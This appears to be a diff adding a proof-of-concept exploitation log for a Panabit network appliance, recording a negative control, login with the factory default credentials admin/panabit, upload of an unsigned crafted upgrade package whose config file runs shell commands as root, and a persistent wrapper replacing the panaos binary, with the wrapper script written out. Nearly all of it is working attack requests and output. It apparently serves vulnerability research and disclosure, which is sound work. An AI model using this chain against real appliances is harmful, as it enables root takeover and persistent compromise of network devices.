@@ -1,0 +1,67 @@
+# (1) negative control: an empty file is rejected by the existence check (ajax_sys_upload:149-154)
+{ "code": 1, "msg": "升级包有问题，UI文件不完整", "data": ""}
+HTTP/1.0 200 OK
+(message = LANG_001: the archive has no "urlencode" entry)
+
+# (2) crafted package (poc/make_syspkg.sh): vendor tree + shell lines in etc/panabit.inf, no signature
+[factory default credential file /usr/ramdisk/admin/.htpasswd]
+admin:panabit
+[package]
+-rw-r--r-- 1 root root 5752275 Dec 29 08:04 /tmp/poc_syspkt.tgz
+bd1cf1fed827e22592ca01f12ea3bd3d  /tmp/poc_syspkt.tgz
+PanabitFREE_TANGr7p5_poc/.htpasswd
+PanabitFREE_TANGr7p5_poc/etc/panabit.inf
+PanabitFREE_TANGr7p5_poc/urlencode
+PanabitFREE_TANGr7p5_poc/bin/panaos
+=== C1 login: POST /login/user.cgi?action=local_login  (admin / panabit, factory default) ===
+{ "code": 0, "msg": "Auth_OK", "pwleft": 0, "token":"5b4a6db1daf254394b189e81ef1ada3f"}
+HTTP/1.0 200 OK
+Set-Cookie: pauser_1798501807=paonline_admin_18050_1798502650_6bb2c1e85a280d85127b8ed65fe8c1e2-443-;Secure=true;Path=/;HTTPOnly
+Set-Cookie: palang=ch;Secure=true;Path=/;
+=== C2 upload: POST /cgi-bin/system/ajax_sys_upload?action=upload_syspkt  (multipart, file=poc_syspkt.tgz) ===
+{ "code": 0, "msg": "OK", "data": {"newdate":"2025-08-27 17:29:31","curjos":"0","newjos":"0","curver":"R8.75[TANG(唐)r7p5]，Build date 2025-08-27 17:29:31","newver":"R8.75[TANG(唐)r7p5]，Build date 2025-08-27 17:29:31"}}
+HTTP/1.0 200 OK
+Content-Type:application/json;charset=gb2312
+[marker written by the sourced etc/panabit.inf (ajax_sys_upload:190)]
+2026-12-29 08:04:11 uploaded-panabit.inf RCE: pid=18058 user=root uid=0 cmdline=/bin/sh ajax_sys_upload 
+uid=0(root) gid=0(root) groups=0(root)
+[staged package /usr/ramdisk/sysupgrade]
+PanabitFREE_TANGr7p5_poc
+-rwxr-xr-x 1 root root     265 Dec 29 07:51 /usr/ramdisk/sysupgrade/PanabitFREE_TANGr7p5_poc/bin/panaos
+-rwxr-xr-x 1 root root 3237072 Aug 27  2025 /usr/ramdisk/sysupgrade/PanabitFREE_TANGr7p5_poc/bin/panaos.real
+-rw-r--r-- 1 root root     457 Dec 29 07:51 /usr/ramdisk/sysupgrade/PanabitFREE_TANGr7p5_poc/etc/panabit.inf
+[bin/panaos on disk before confirm]
+-rwxr-xr-x 1 root root 3237072 Dec 29 07:49 /usr/panabit/bin/panaos
+-rwxr-xr-x 1 root root 3237072 Dec 29 07:50 /usr/ramdisk/bin/panaos
+c43b655e8266bd0ea1b44a79d1fffad0  /usr/panabit/bin/panaos
+exit=0
+
+# (3) the browser's "confirm" button: action=upgrade_sys_yes -> ipe_monitor upgrade_system
+=== C3 confirm: POST /cgi-bin/system/ajax_sys_upload?action=upgrade_sys_yes&method=sys ===
+08:04:19
+{ "code": 0, "msg": "OK", "data": ""}
+HTTP/1.0 200 OK
+Content-Type:application/json;charset=gb2312
+08:04:50
+[success flag touched by ipe_monitor upgrade_system (ipe_monitor:226)]
+-rw-r--r-- 1 root root 0 Dec 29 08:04 /usr/ramdisk/tmp/sys_up_success
+[files in the persistent application partition /usr/panabit]
+-rwxr-xr-x 1 root root     265 Dec 29 08:04 /usr/panabit/bin/panaos
+-rwxr-xr-x 1 root root 3237072 Dec 29 08:04 /usr/panabit/bin/panaos.real
+-rw-r--r-- 1 root root      39 Dec 29 08:04 /usr/panabit/poc_upload_inf_rce_persistent.txt
+-rw-r--r-- 1 root root       4 Dec 29 08:04 /usr/panabit/urlencode
+[/usr/panabit/bin/panaos is now]
+#!/bin/sh
+# B08-25 PoC: attacker-controlled panaos installed through the unsigned web upload
+echo "$(date '+%F %T') attacker panaos wrapper executed: pid=$$ user=$(id -un) argv0=$0 args=$*" >> /tmp/poc_panaos_wrapper_rce.txt
+exec "$(dirname "$0")/panaos.real" "$@"
+[wrapper executed by ipectrl start inside upgrade_system]
+2026-12-29 08:04:23 attacker panaos wrapper executed: pid=19207 user=root argv0=/usr/ramdisk/bin/panaos args=
+[processes]
+19211     1 root     /usr/ramdisk/bin/panaos.real
+19216 19211 root     /usr/ramdisk/bin/panaos.real
+19246     1 root     /usr/ramdisk/bin/ipe_httpd -C /usr/panaetc/httpd.conf
+19247     1 root     /bin/sh /usr/ramdisk/bin/ipe_monitor
+[engine]
+cfgload=1
+exit=0
